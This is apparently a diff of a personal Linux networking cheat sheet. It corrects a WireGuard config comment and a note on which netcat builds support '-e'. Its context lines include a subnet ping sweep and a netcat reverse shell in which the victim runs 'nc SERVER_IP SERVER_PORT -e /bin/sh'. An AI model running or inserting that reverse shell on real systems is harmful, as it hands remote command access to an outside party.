@@ -98,7 +98,7 @@ zgrep --extended-regexp "Commandline: apt(|-get)" /var/log/apt/history.log*
 [Interface]
 PostUp = DEFRT=$(ip route show default | cut --delimiter=' ' --fields=2-); for NET in 192.168.0.0/16 169.254.0.0/16 172.16.0.0/12 100.64.0.0/10 10.0.0.0/8; do ip route add $NET $DEFRT protocol 127; done
 PreDown = ip route flush protocol 127
-#! Also allow your DNS in AllowedPeers with /32 if it's in wg network
+#! Also allow your DNS in AllowedIPs with /32 if it's in wg network
 ```
 
 [or one of the cool ways to do that](https://www.wireguard.com/netns/)
@@ -257,7 +257,7 @@ subnet='192.168.1'; for i in {0..255}; do timeout 0.5 ping -c1 $subnet.$i; done
 
 ### send nc/netcat/croc etc
 
-- use GNU or OpenBSD version of `nc` (not libressl)
+- use GNU/traditional `nc` (OpenBSD version has no `-e`)
 - `nc` reverse shell
   - attacker listens `nc -vlp SERVER_PORT 2>&1 | tee -a console.log`
   - victim sends `nc SERVER_IP SERVER_PORT -e /bin/sh`
